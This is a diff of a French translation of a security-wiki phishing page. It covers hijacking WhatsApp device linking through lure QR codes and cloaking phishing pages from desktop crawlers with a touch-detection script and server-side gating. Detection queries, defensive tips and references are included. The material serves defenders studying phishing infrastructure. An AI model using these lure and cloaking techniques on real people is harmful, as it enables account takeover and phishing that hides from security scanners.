-## Mobile Phishing & Malicious App Distribution (Android & iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>Hameçonnage mobile et distribution d’applications malveillantes (Android et iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### Détournement de l’association d’un appareil WhatsApp via l’ingénierie sociale par QR code
-* Une page leurre (par exemple, un faux « canal » d’un ministère ou d’un CERT) affiche un QR code WhatsApp Web/Desktop et demande à la victime de le scanner, ajoutant silencieusement l’attaquant comme **appareil lié**.<sup>[[12]](#references)</sup>
-* L’attaquant accède immédiatement aux conversations et aux contacts jusqu’à la suppression de la session. Les victimes peuvent ensuite voir une notification indiquant qu’un « nouvel appareil a été associé » ; les défenseurs peuvent rechercher les événements d’association d’appareils inattendus survenus peu après la visite de pages QR non fiables.
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>Détournement de l’association d’appareils WhatsApp par ingénierie sociale au moyen d’un code QR
+* Une page leurre (p. ex., un faux « canal » de ministère/CERT) affiche un code QR WhatsApp Web/Desktop et demande à la victime de le scanner, ajoutant discrètement l’attaquant comme **appareil associé**.<sup>[[12]](#references)</sup>
+* L’attaquant accède immédiatement aux conversations et aux contacts jusqu’à la suppression de la session. Les victimes peuvent ensuite voir une notification indiquant qu’un « nouvel appareil a été associé » ; les défenseurs peuvent rechercher les événements inattendus d’association d’appareils survenant peu après des visites de pages QR non fiables.
 
-### Phishing ciblant les appareils mobiles pour contourner les crawlers/sandboxes
-Les opérateurs font de plus en plus passer leurs flux de phishing par une simple vérification de l’appareil afin que les crawlers de bureau n’atteignent jamais les pages finales. Un schéma courant consiste en un petit script qui vérifie la présence d’un DOM compatible avec les interactions tactiles et envoie le résultat à un endpoint serveur ; les clients non mobiles reçoivent une réponse HTTP 500 (ou une page blanche), tandis que les utilisateurs mobiles voient le flux complet.<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>Hameçonnage réservé aux mobiles pour échapper aux robots d’exploration et aux environnements de test
+Les opérateurs conditionnent de plus en plus leurs flux d’hameçonnage à une simple vérification de l’appareil, afin que les robots d’exploration sur ordinateur n’atteignent jamais les pages finales. Un schéma courant consiste en un petit script qui vérifie la présence d’un DOM compatible avec les interactions tactiles et envoie le résultat à un point de terminaison du serveur ; les clients non mobiles reçoivent une erreur HTTP 500 (ou une page blanche), tandis que les utilisateurs mobiles accèdent à l’intégralité du flux.<sup>[[7]](#references)</sup>
 
-Extrait minimal côté client (logique typique) :
+Extrait client minimal (logique typique) :
 
 ```html
 <script src="/static/detect_device.js"></script>
 ```
 
-`detect_device.js` logique (simplifiée) :
+Logique de `detect_device.js` (simplifiée) :
 
 ```javascript
 const isMobile = ('ontouchstart' in document.documentElement);
@@ -691,32 +691,32 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
 Comportement du serveur souvent observé :
 - Définit un cookie de session lors du premier chargement.
 - Accepte `POST /detect {"is_mobile":true|false}`.
-- Renvoie une erreur 500 (ou un contenu factice) aux GET suivants lorsque `is_mobile=false` ; ne sert le contenu de phishing que si `true`.
+- Renvoie une erreur 500 (ou un espace réservé) aux requêtes GET suivantes lorsque `is_mobile=false` ; ne diffuse du contenu d’hameçonnage que si `true`.
 
 Pistes de recherche et heuristiques de détection :
 - Requête urlscan : `filename:"detect_device.js" AND page.status:500`
-- Télémétrie Web : séquence `GET /static/detect_device.js` → `POST /detect` → HTTP 500 pour les appareils non mobiles ; les parcours légitimes des victimes sur mobile renvoient 200, suivis de HTML/JS.
-- Bloquer ou examiner les pages qui conditionnent leur contenu exclusivement à `ontouchstart` ou à des vérifications similaires de l’appareil.
+- Télémétrie Web : séquence `GET /static/detect_device.js` → `POST /detect` → HTTP 500 pour les appareils non mobiles ; les parcours légitimes des victimes sur mobile renvoient une réponse 200, suivie de HTML/JS.
+- Bloquez ou examinez attentivement les pages qui conditionnent le contenu exclusivement à `ontouchstart` ou à des vérifications similaires de l’appareil.
 
 Conseils de défense :
-- Exécuter les crawlers avec des empreintes similaires à celles d’un appareil mobile et JavaScript activé afin de révéler le contenu masqué.
-- Déclencher une alerte en cas de réponses 500 suspectes suivant `POST /detect` sur des domaines récemment enregistrés.
+- Exécutez les robots d’exploration avec des empreintes similaires à celles d’un mobile et JavaScript activé afin de révéler le contenu masqué.
+- Déclenchez une alerte en cas de réponses 500 suspectes après `POST /detect` sur des domaines récemment enregistrés.
 
 ## <span class="translation-source-anchor" id="references"></span>Références
 
-- [1] [Génération de variantes de domaines utilisées dans le phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
-- [2] [Détecter le phishing : outils et techniques (0xPatrik)](https://0xpatrik.com/phishing-domains/)
-- [3] [Voler des identifiants et contourner la 2FA avec noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
-- [4] [Vol de sessions et contournement de la 2FA avec EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
+- [1] [Générer des variantes de domaines utilisées dans des campagnes d’hameçonnage (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [2] [Détecter l’hameçonnage : outils et techniques (0xPatrik)](https://0xpatrik.com/phishing-domains/)
+- [3] [Voler des identifiants et contourner l’authentification à deux facteurs avec noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
+- [4] [Vol de sessions et contournement de l’authentification à deux facteurs avec EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
 - [5] [Comment installer et configurer DKIM avec Postfix sur Debian Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [Rapport mondial 2025 de Unit 42 sur la réponse aux incidents – Édition ingénierie sociale](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Smishing silencieux – infrastructure de phishing réservée aux mobiles et heuristiques (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [La prochaine frontière des attaques par assemblage à l’exécution : exploiter les LLM pour générer du JavaScript de phishing en temps réel](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Usurpation d’identité, détournement de clics et TDS : plongée dans un écosystème de distribution de malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [6] [Rapport mondial 2025 de réponse aux incidents de Unit 42 – édition sur l’ingénierie sociale](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [Smishing furtif – infrastructure d’hameçonnage réservée aux mobiles et heuristiques (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [La prochaine frontière des attaques par assemblage à l’exécution : exploiter les LLM pour générer du JavaScript d’hameçonnage en temps réel](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [Usurpation d’identité, détournement de clics et TDS : au cœur d’un écosystème de distribution de logiciels malveillants](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
 - [10] [Bitsquatting de Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Détournement du trafic vers windows.com de Microsoft par bit flipping (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
-- [12] [L’amour ? En réalité : une fausse application de rencontre utilisée comme leurre dans une campagne de spyware ciblée au Pakistan](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
-- [13] [Indicateurs de compromission et échantillons d’ESET GhostChat](https://github.com/eset/malware-ioc/tree/master/ghostchat)
-- [14] [Dévoiler AdFection : comment Discover-Tech a transformé les publicités ciblées en vecteur de diffusion de spyware mercenaire sans clic](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
+- [11] [Détournement du trafic vers windows.com de Microsoft par inversion de bits (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [12] [L’amour ? En réalité : une fausse application de rencontres utilisée comme leurre dans une campagne ciblée de logiciels espions au Pakistan](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
+- [13] [Indicateurs de compromission et échantillons de GhostChat d’ESET](https://github.com/eset/malware-ioc/tree/master/ghostchat)
+- [14] [Révélation d’AdFection : comment Discover-Tech a transformé les publicités ciblées en vecteur de logiciels espions mercenaires sans clic](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
